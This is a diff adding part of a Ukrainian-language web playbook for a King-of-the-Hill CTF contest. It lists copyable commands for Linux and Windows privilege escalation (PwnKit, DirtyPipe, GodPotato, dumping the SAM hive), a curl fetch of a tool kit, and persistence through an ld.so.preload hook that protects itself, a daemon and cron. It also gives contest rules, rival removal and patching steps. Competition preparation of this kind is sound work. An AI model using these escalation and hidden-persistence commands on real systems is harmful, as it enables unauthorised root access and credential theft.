+  {h:'Пароль підходить?',ok:1,items:[
+   {c:'su - root',n:'введи знайдений пароль'},
+   {c:'sudo -l',n:'або одразу sudo з ним'},
+   {c:'mysql -u root -p',n:'часто root без пароля'},
+  ]},
+ ],
+ next:['root','pvelin']},
+
+pvelin:{tier:1,cat:'foot',kick:'гілка · linux',title:'Privesc: Linux',tag:'тріаж 90 с',
+ sub:'12 векторів за пріоритетом',
+ desc:'Повний розбір — docs/PRIVESC-LINUX.md. Тут — те, що робиш першим. Один вектор = максимум 5 хв, не вийшло → наступний.',
+ groups:[
+  {h:'Тріаж (90 с)',items:[
+   {c:'id; sudo -n -l 2>&1 | head -40; uname -a; cat /etc/os-release | head -3',n:'хто я, що дозволено, яке ядро'},
+   {c:'getcap -r / 2>/dev/null; find / -xdev -perm -4000 -type f 2>/dev/null',n:'capabilities і SUID'},
+   {c:'ss -tlnp; ps auxf --width 200 | head -40',n:'що слухає, що крутиться'},
+   {c:'ls -la /etc/cron.* /var/spool/cron 2>/dev/null; find / -writable -type d 2>/dev/null | grep -vE "^/(proc|sys|run)"',n:'cron і writable-теки'},
+  ]},
+  {h:'Найшвидші вектори',items:[
+   {c:'sudo -n -l',n:'NOPASSWD на бінарник → GTFOBins → root за 10 с'},
+   {c:'ls -la /opt /usr/local/bin /home/*/',n:'кастомні SUID/скрипти оргів — майже завжди тут'},
+   {c:'cat /etc/passwd | grep -v nologin; ls -la /etc/sudoers.d/',n:'зайві root-акаунти, writable sudoers'},
+  ]},
+  {h:'CVE (остання черга)',items:[
+   {c:'./PwnKit',n:'polkit 0.105–0.120 — перший серед CVE'},
+   {c:'./dirtypipe /etc/passwd 1',n:'ядро 5.8–5.16.11'},
+   {c:'sudo -V | head -2',n:'sudo 1.8.2–1.9.5p1 = Baron Samedit'},
+  ]},
+ ],
+ next:['root']},
+
+pvewin:{tier:1,cat:'foot',kick:'гілка · windows',title:'Privesc: Windows',tag:'якщо ціль win',
+ sub:'токени · сервіси · ACL',
+ desc:'Якщо ціль виявиться Windows — той самий таймлайн, інший інструмент. Деталі: docs/PRIVESC-WINDOWS.md.',
+ groups:[
+  {h:'Тріаж 60 с',items:[
+   {c:'whoami /all',n:'привілеї: SeImpersonate? SeBackup?'},
+   {c:'systeminfo | findstr /B /C:"OS Name" /C:"OS Version"; wmic qfe list brief',n:'версія і патчі'},
+   {c:'net localgroup administrators; cmdkey /list',n:'хто адмін, які креденшели в кеші'},
+  ]},
+  {h:'Найшвидше',items:[
+   {c:'.\\GodPotato.exe -cmd "cmd /c whoami"',n:'SeImpersonate → SYSTEM, працює без Spooler'},
+   {c:'.\\PrintSpoofer.exe -i -c cmd',n:'потрібен активний Print Spooler'},
+   {c:'reg save HKLM\\SAM C:\\Windows\\Temp\\SAM /y',n:'SeBackupPrivilege → хеші'},
+  ]},
+ ],
+ next:['root']},
+
+root:{tier:2.5,cat:'root',kick:'етап 2.5',title:'Ми root',tag:'id → uid 0',
+ sub:'не святкуй — біжи до гори',
+ desc:'Правило таймлайну: гора важить більше, ніж ще один сканер. Root є → відразу deploy.sh, а не «подивлюсь, що ще цікавого».',
+ groups:[
+  {h:'Перевірка',ok:1,items:[
+   {c:'id',n:'має бути uid=0(root)'},
+  ]},
+  {h:'Відразу гору',ok:1,items:[
+   {c:'mkdir -p /root/.kc && cd /root/.kc && curl -s http://10.8.<G>.x:8080/kit.tgz | tar -xzf -',n:'доставити kit (на Kali: cd ~/ctf/kothkit && tar -czf kit.tgz . && python3 -m http.server 8080)'},
+   {c:'cd /root/.kc && bash deploy.sh',n:'тег mohyla за замовчуванням, preload + демон + cron'},
+  ]},
+  {h:'Або без http, якщо є ssh',items:[
+   {c:'tar -C ~/ctf/kothkit -czf - . | ssh root@10.0.<G>0.10 "mkdir -p /root/.kc && tar -C /root/.kc -xzf -"',n:'виконується на Kali'},
+  ]},
+ ],
+ next:['king']},
+
+king:{tier:3,cat:'hold',kick:'етап 3',title:'Взяти гору',tag:'5–7 хв',
+ sub:'перевір те, що бачить скоринг',
+ desc:'deploy.sh пише тег у king.txt, ставить +i +a і піднімає три шари захисту. Перевіряй саме те, що читає платформа — cat, а не власні припущення.',
+ groups:[
+  {h:'Що робить deploy.sh',ok:1,items:[
+   {c:'bash deploy.sh',n:'[1] /root/.kc  [2] king.txt→mohyla  [3] kingd  [4] preload  [5] cron  [6] verify'},
+   {c:'bash deploy.sh --no-preload',n:'тихіше: тільки демон + cron, без ld.so.preload'},
+   {c:'bash deploy.sh --interval 50 --ro',n:'агресивніше + bind-mount ro'},
+  ]},
+  {h:'Перевірка (обов’язково)',ok:1,items:[
+   {c:'/root/.kc/kingd --status',n:'exit 0 і held=1'},
+   {c:'cat /root/king.txt',n:'рівно: mohyla'},
+   {c:'lsattr /root/king.txt',n:'має бути i і a'},
+  ]},
+  {h:'Якщо щось не так',items:[
+   {c:'bash deploy.sh',n:'теги в /root/.kc/tag і /etc/kingguard.tag розійшлися → перезапише обидва'},
+  ]},
+ ],
+ next:['hold','mon','kick','patch','nope']},
+
+hold:{tier:4,cat:'hold',kick:'етап 4',title:'Тримати: шари',tag:'10–40 хв',
+ sub:'preload → демон → cron',
+ desc:'Три незалежні шари: обійшов preload — ловить демон; вбив демона — ловить cron. Статичні бінарники не вантажать preload, тому працюють навіть на зараженій машині.',
+ groups:[
+  {h:'Що стоїть',ok:1,items:[
+   {c:'cat /etc/ld.so.preload; ls -la /root/.kc; cat /dev/shm/.kc.pid',n:'preload → наш .so, pid демона'},
+   {c:'cat /etc/cron.d/.kc',n:'watchdog: kingd --once щохвилини'},
+  ]},
+  {h:'Наш preload сам себе захищає',items:[
+   {c:'/root/.kc/kgremove --list',n:'що зараз у ld.so.preload'},
+   {c:'/root/.kc/kgremove --purge',n:'зняти (звичайний rm не може — він теж під хуком)'},
+  ]},
+  {h:'Відкат',items:[
+   {c:'/root/.kc/kgremove --purge; kill "$(cat /dev/shm/.kc.pid)" 2>/dev/null; rm -rf /root/.kc /etc/cron.d/.kc /etc/kingguard.tag; chattr -i -a /root/king.txt',n:'повне прибирання'},
+  ]},
+ ],
+ next:['mon','kick']},
+
+mon:{tier:4,cat:'hold',kick:'етап 4',title:'Моніторинг',tag:'дашборд',
+ sub:'10 секцій, оновлення 3 с',
+ desc:'Прапорці читаються з kingd --status, а не з lsattr: lsattr — змінний бінарник, його підмінюють. Секція tamper показує підміну.',
+ groups:[
+  {h:'Живий екран',ok:1,items:[
+   {c:'/root/.kc/kothmon.sh -t mohyla',n:'king · who · net · proc · hidden · tamper · auth · loot · flags'},
+   {c:'/root/.kc/kothmon.sh -l 1 -o /root/.kc/mon.log -t mohyla',n:'один знімок у лог (для cron)'},
+  ]},
+  {h:'На що реагувати',items:[
+   {c:'king = [NOT OURS]',n:'хтось переписав → deploy.sh ще раз'},
+   {c:'hidden: PIDs invisible to ps',n:'чужий руткіт → kgremove, потім procscan'},
+   {c:'tamper: SCRIPT(!) lsattr',n:'підмінили утиліту → дивись procscan, не вір ps'},
+   {c:'socket: /tmp/... owner=root',n:'TMUX-хайджек: чужа tmux-сесія = миттєвий root'},
+  ]},
+  {h:'Статичні очі',items:[
+   {c:'/root/.kc/procscan --compare',n:'PID-и, яких не бачить hooked ps'},
+   {c:'/root/.kc/procscan --hidden',n:'усе з gid != 0'},
+  ]},
+ ],
+ next:['kick']},
+
+kick:{tier:4,cat:'hold',kick:'етап 4',title:'Вибити суперника',tag:'у межах правил',
+ sub:'спершу точку входу, потім сесію',
+ desc:'Справжнє вибивання — прибрати його точку входу. Одноразовий кік сесії — сіра зона (3.3, «з мірою»). Циклічний pkill — бан.',
+ groups:[
+  {h:'Хто це',items:[
+   {c:'who -u; ss -tnp state established',n:'сесії та з’єднання'},
+  ]},
+  {h:'Прибрати вхід (головне)',ok:1,items:[
+   {c:'sed -i "/<його-ключ>/d" /root/.ssh/authorized_keys',n:'чужий ключ'},
+   {c:'crontab -l -u www-data | grep -v "curl\\|wget\\|/tmp/" | crontab -u www-data -',n:'чужий beacon у cron'},
+   {c:'find / -xdev -perm -4000 -newer /root/.kc/tag -type f -exec chmod u-s {} \\;',n:'свіжий SUID = чужий бекдор'},
+  ]},
+  {h:'І лише потім — сесія',items:[
+   {c:'pkill -KILL -t pts/3',n:'одноразово, після закриття дірки'},
+  ]},
+  {h:'Бан (3.3/3.5)',bad:1,items:[
+   {c:'while true; do pkill -f ...; done',n:'DoS, моніторинг це бачить'},
+   {c:'cat /dev/urandom > /dev/pts/3',n:'псує термінал, нічого не дає'},
+  ]},
+ ],
+ next:['patch']},
+
+patch:{tier:4,cat:'hold',kick:'етап 4',title:'Патчити',tag:'40–55 хв',
+ sub:'10% балів за поведінку',
+ desc:'Правило 3.3 прямо заохочує закривати дірки, якими зайшли. Сервіс має лишитись живим — інакше це вже «видалення сервісу».',
+ groups:[
+  {h:'Порядок',ok:1,items:[
+   {c:'cp -a /var/www/html /var/www/html.bak_$(date +%s)',n:'1. бекап'},
+   {c:'nginx -t && systemctl reload nginx',n:'2. перевір синтаксис, потім reload'},
+   {c:'curl -sS -o /dev/null -w "%{http_code}\\n" http://127.0.0.1/',n:'3. сервіс живий → 200'},
+   {c:'echo "$(date -Is) patched <vuln> in <file>" >> /root/.kc/changes.log',n:'4. зафіксувати для оргів'},
+  ]},
+  {h:'Ніколи (ламає скоринг)',bad:1,items:[
+   {c:'chmod 000 /root/king.txt',n:'платформа не прочитає — очки не йдуть нікому'},
+   {c:'rm /root/king.txt',n:'нема файла — нема балів, і це виглядає як саботаж'},
+   {c:'iptables -A INPUT -p tcp --dport 80 -j DROP',n:'пряма заборона 3.3'},
+  ]},
+ ],
+ next:['nope']},
+
+nope:{tier:4,cat:'root',kick:'межа',title:'Що заборонено',tag:'3.3 · 3.5 · 3.6',
+ sub:'за це знімають бали',
+ desc:'Три числа, які вирішують 40% оцінки (30% AI + 10% поведінка). Повна таблиця — docs/RULES-MAP.md.',
+ groups:[
+  {h:'Бан',bad:1,items:[
+   {c:'shutdown / reboot / sc delete',n:'3.3 — не вимикати машину, не видаляти сервіси'},
+   {c:'iptables -A ... -j DROP',n:'3.3 — пряма заборона блокувати фаєрволом'},
+   {c:'видалити або змінити bestCTF{...}',n:'3.3 — прапорці не чіпати, тільки здавати'},
+   {c:'while true; do pkill; done',n:'3.3/3.5 — DoS'},
+   {c:'скан 10.0.<інші>0.10 або 10.8.<інші>.x',n:'3.2/3.4 — чужа інфраструктура'},
+   {c:'будь-який запит до AI-сервісу',n:'3.6 — 30% балів, навіть ненавмисний'},
+  ]},
+  {h:'Натомість',ok:1,items:[
+   {c:'chattr +i /root/king.txt',n:'дозволено: це штатна механіка KotH, файл лишається читабельним'},
+   {c:'pkill -KILL -t pts/N',n:'одноразово — сіра зона, «з мірою»'},
+   {c:'патч власного веб-додатку',n:'заохочується правилом 3.3'},
+  ]},
+ ],
+ next:['entry']}
+
+};
+
+// ---------------------------------------------------------------- graph render
+const tiersEl = document.getElementById('tiers');
+const wiresEl = document.getElementById('wires');
+const pk = document.getElementById('pkick'), pt = document.getElementById('ptitle'),
+      pd = document.getElementById('pdesc'), pb = document.getElementById('pbody'),
+      ph = document.getElementById('phead');
+let current = null;
+
+const buckets = {};
+Object.entries(N).forEach(([id, n]) => (buckets[n.tier] ||= []).push(id));
+
+Object.keys(buckets).map(Number).sort((a, b) => a - b).forEach(t => {
+  const tierDiv = document.createElement('div');
+  tierDiv.className = 'tier' + (t === 0 ? ' entry' : '');
+  const lab = document.createElement('div');
+  lab.className = 'tier-label';
+  lab.textContent = TIERLABEL[t] || ('рівень ' + t);
+  tierDiv.appendChild(lab);
+
+  buckets[t].forEach(id => {
+    const n = N[id];
+    const b = document.createElement('button');
+    b.type = 'button';
+    b.className = 'node ' + CAT[n.cat];
+    b.dataset.id = id;
+    if (t === 2.5 || t === 3) b.classList.add('wide');
+    b.innerHTML = '<span class="tag"></span><span class="nt"></span><span class="ns"></span>';
+    b.querySelector('.tag').textContent = n.tag;
+    b.querySelector('.nt').textContent = n.title;
+    b.querySelector('.ns').textContent = n.sub;
+    b.addEventListener('click', () => select(id));
+    tierDiv.appendChild(b);
+  });
+  tiersEl.appendChild(tierDiv);
+});
+
+// ---------------------------------------------------------------- panel render
+function select(id) {
+  const n = N[id];
+  current = id;
+  document.querySelectorAll('.node').forEach(x =>
+    x.classList.toggle('active', x.dataset.id === id));
+
+  ph.className = 'panel-head ' + CAT[n.cat];
+  ph.style.color = '';
+  pk.textContent = n.kick;
+  pt.textContent = n.title;
+  pd.textContent = n.desc;
+  pb.innerHTML = '';
+
+  n.groups.forEach(g => {
+    const gd = document.createElement('div');
+    gd.className = 'grp' + (g.bad ? ' warn' : g.ok ? ' ok' : '');
+    const h = document.createElement('h3');
+    const dot = document.createElement('span');
+    dot.className = 'dot';
+    h.append(dot, document.createTextNode(g.h));
+    gd.appendChild(h);
+
+    g.items.forEach(it => {
+      const cmd = document.createElement('div');
+      cmd.className = 'cmd' + (g.bad ? ' bad' : '');
+      const pre = document.createElement('pre');
+      pre.textContent = it.c;
+      const cp = document.createElement('button');
+      cp.className = 'cp';
+      cp.type = 'button';
+      cp.textContent = '⧉';
+      cp.title = 'копіювати';
+      cp.addEventListener('click', () => copy(it.c, cp));
+      cmd.append(pre, cp);
+      if (it.n) {
+        const nn = document.createElement('span');
+        nn.className = 'note';
+        nn.textContent = it.n;
+        cmd.appendChild(nn);
+      }
+      gd.appendChild(cmd);
+    });
+    pb.appendChild(gd);
+  });
+
+  if (n.next && n.next.length) {
+    const nx = document.createElement('div');
+    nx.className = 'nexts';
+    const lb = document.createElement('div');
+    lb.className = 'lbl';
+    lb.textContent = 'куди далі';
+    const row = document.createElement('div');
+    row.className = 'row';
+    n.next.forEach(nid => {
+      const g = document.createElement('button');
+      g.type = 'button';
+      g.className = 'goto';
+      g.textContent = N[nid].title;
+      g.addEventListener('click', () => { select(nid); scrollToNode(nid); });
+      row.appendChild(g);
+    });
+    nx.append(lb, row);
+    pb.appendChild(nx);
+  }
+
+  pb.scrollTop = 0;
+  drawWires();
+}
+
+function scrollToNode(id) {
+  const el = document.querySelector('.node[data-id="' + id + '"]');
+  if (el && window.matchMedia('(max-width:960px)').matches) {
+    el.scrollIntoView({ behavior: 'smooth', block: 'center' });
+  }
+}
+
+// ---------------------------------------------------------------- copy
+function copy(text, btn) {
+  const ok = () => {
+    btn.textContent = '✓';
+    btn.classList.add('done');
+    setTimeout(() => { btn.textContent = '⧉'; btn.classList.remove('done'); }, 1100);
+  };
+  try {
+    navigator.clipboard.writeText(text).then(ok, () => fallback(text, ok));
+  } catch (e) { fallback(text, ok); }
+}
+function fallback(text, ok) {
+  const ta = document.createElement('textarea');
+  ta.value = text;
+  ta.style.cssText = 'position:fixed;opacity:0';
+  document.body.appendChild(ta);
+  ta.select();
+  try { document.execCommand('copy'); ok(); } catch (e) {}
+  ta.remove();
+}
+
+// ---------------------------------------------------------------- wires
+function drawWires() {
+  const host = wiresEl.parentElement;
+  const hb = host.getBoundingClientRect();
+  wiresEl.setAttribute('viewBox', `0 0 ${hb.width} ${hb.height}`);
+  wiresEl.innerHTML = '';
+
+  const box = el => {
+    const r = el.getBoundingClientRect();
+    return { x: r.left - hb.left, y: r.top - hb.top, w: r.width, h: r.height,
+             cx: r.left - hb.left + r.width / 2, cy: r.top - hb.top + r.height / 2 };
+  };
+
+  // Draw only the edges of the selected node. Rendering every edge at once
+  // produces 30 crossing curves that run through the node boxes and turn the
+  // graph into spaghetti; one node's neighbourhood reads as a path instead.
+  Object.entries(N).forEach(([id, n]) => {
+    (n.next || []).forEach(nid => {
+      if (current !== id && current !== nid) return;
+      const a = document.querySelector('.node[data-id="' + id + '"]');
+      const b = document.querySelector('.node[data-id="' + nid + '"]');
+      if (!a || !b) return;
+      const p1 = box(a), p2 = box(b);
+      const active = true;   // only the active neighbourhood is drawn
+      const path = document.createElementNS('http://www.w3.org/2000/svg', 'path');
+      const down = p2.cy > p1.cy;
+      const y1 = down ? p1.y + p1.h : p1.y;
+      const y2 = down ? p2.y : p2.y + p2.h;
+      const my = (y1 + y2) / 2;
+      path.setAttribute('d', `M${p1.cx},${y1} C${p1.cx},${my} ${p2.cx},${my} ${p2.cx},${y2}`);
+      path.setAttribute('fill', 'none');
+      path.setAttribute('stroke', active ? accentOf(id) : 'var(--line)');
+      path.setAttribute('stroke-width', active ? 1.8 : 1.1);
+      path.setAttribute('stroke-dasharray', active ? '0' : '4 4');
+      path.setAttribute('opacity', active ? '.95' : '.55');
+      wiresEl.appendChild(path);
+    });
+  });
+}
+
+function accentOf(id) {
+  const cat = N[id].cat;
+  return getComputedStyle(document.documentElement)
+    .getPropertyValue({ recon:'--crown', svc:'--link', foot:'--violet',
+                        root:'--danger', hold:'--ok' }[cat]).trim();
+}
+
+// ---------------------------------------------------------------- theme
+const rootEl = document.documentElement;
+const themeBtn = document.getElementById('theme');
+if (window.matchMedia && window.matchMedia('(prefers-color-scheme: light)').matches) {
+  rootEl.dataset.theme = 'light';
+}
+themeBtn.addEventListener('click', () => {
+  rootEl.dataset.theme = rootEl.dataset.theme === 'dark' ? 'light' : 'dark';
+  drawWires();
+});
+
+// ---------------------------------------------------------------- boot
+window.addEventListener('resize', () => {
+  clearTimeout(window.__rt);
+  window.__rt = setTimeout(drawWires, 120);
+});
+window.addEventListener('load', () => { select('entry'); setTimeout(drawWires, 60); });
+select('entry');
+setTimeout(drawWires, 60);
+</script>
 </body>
 </html>
